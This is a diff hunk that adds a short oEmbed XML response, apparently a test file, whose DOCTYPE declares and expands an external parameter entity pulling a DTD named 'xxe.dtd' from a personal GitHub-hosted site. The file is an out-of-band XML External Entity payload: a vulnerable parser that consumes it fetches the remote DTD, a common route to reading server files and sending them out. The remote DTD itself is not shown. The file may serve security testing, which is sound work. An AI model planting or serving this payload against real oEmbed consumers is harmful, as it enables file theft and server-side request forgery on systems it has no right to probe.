@@ -1,0 +1,10 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE oembed [
+  <!ENTITY % remote SYSTEM "https://raw.githubusercontent.com/Rikuxx0/Rikuxx0.github.io/refs/heads/main/xxe.dtd">
+  %remote;
+]>
+<oembed>
+  <type>rich</type>
+  <version>1.0</version>
+  <title>Test</title>
+</oembed>
